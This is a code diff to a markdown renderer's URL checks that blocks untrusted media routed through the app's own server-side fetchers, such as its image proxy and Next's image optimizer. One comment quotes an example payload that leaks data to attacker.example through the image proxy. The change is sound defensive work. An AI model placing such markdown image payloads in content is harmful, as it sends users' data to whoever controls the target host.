@@ -76,14 +76,60 @@ export function resolveAppOriginUrl(url: string, origins: AppOrigins = readAppOr
 }
 
 /**
- * Whether `url` loads from the app itself rather than from a third party.
- * Untrusted markdown may only load media from here: a third-party `<img src>`
- * is a request the content's author receives, with whatever the URL carries.
- * Pass `origins` to decide against a snapshot (a render that must give the
- * server's answer while it hydrates); it defaults to the app's origins now.
+ * Paths on the app's origin that fetch a URL from their query string on the server: the hub's image proxy, OG scraper,
+ * OG card and video poster, and Next's image optimizer in front of them. To the browser they are the app; the request still
+ * reaches the URL they are given, so `![](/api/image-proxy?url=https://attacker.example/?d=…)` leaks as a third-party
+ * image does. Matched at any segment boundary, so a prefix in front of them (a tenant's `/content/` proxy to the hub)
+ * matches too.
+ *
+ * The list lives here, not with each host, because the host that renders the markdown is not always the one that owns
+ * the fetcher: OpenFrame renders it and reaches the hub's under `/content/`. A new hub route that fetches a URL from its
+ * query string is added here.
  */
-export function isAppOriginUrl(url: string, origins?: AppOrigins): boolean {
-  return resolveAppOriginUrl(url, origins) !== null;
+const URL_FETCHER_PATH_RE =
+  /(?:^|\/)(?:api\/image-proxy|api\/(?:blog\/)?og-scraper|api\/og-placeholder|api\/video-poster|_next\/image)(?:\/|$)/i;
+
+/**
+ * Whether `pathname` is one of the URL fetchers, decided on the path a server routes: percent-decoded, with repeated
+ * slashes and backslashes read as one slash. A path that does not decode is treated as one: a media URL has no reason
+ * to carry a broken escape.
+ */
+function isUrlFetcherPath(pathname: string): boolean {
+  let decoded: string;
+  try {
+    decoded = decodeURIComponent(pathname);
+  } catch {
+    return true;
+  }
+  return URL_FETCHER_PATH_RE.test(decoded.replace(/[\\/]+/g, '/'));
+}
+
+/**
+ * Whether untrusted markdown may load media from `url`: it is the app's, and not one of the app's URL fetchers.
+ * A third-party `<img src>` is a request the content's author receives, with whatever the URL carries, and so is a
+ * fetcher's. Pass `origins` to decide against a snapshot (a render that must give the server's answer while it
+ * hydrates); it defaults to the app's origins now.
+ */
+export function isAppMediaUrl(url: string, origins?: AppOrigins): boolean {
+  const target = resolveAppOriginUrl(url, origins);
+  return target !== null && !isUrlFetcherPath(target.pathname);
+}
+
+/**
+ * The URL a notice names for blocked media, as `absoluteHttpUrl` gives it. For one of the app's URL fetchers it is the
+ * URL the fetcher was given (`url=`, `src=`, through a fetcher in front of another), so the notice names the site the
+ * request ends up at rather than the app.
+ */
+export function blockedMediaUrl(url: string, origins: AppOrigins = readAppOrigins()): string | null {
+  let current = url.trim();
+  for (let hop = 0; hop < 3; hop++) {
+    const target = resolveAppOriginUrl(current, origins);
+    if (!target || !isUrlFetcherPath(target.pathname)) break;
+    const inner = target.searchParams.get('url') ?? target.searchParams.get('src');
+    if (!inner) break;
+    current = inner.trim();
+  }
+  return absoluteHttpUrl(current, origins);
 }
 
 /**
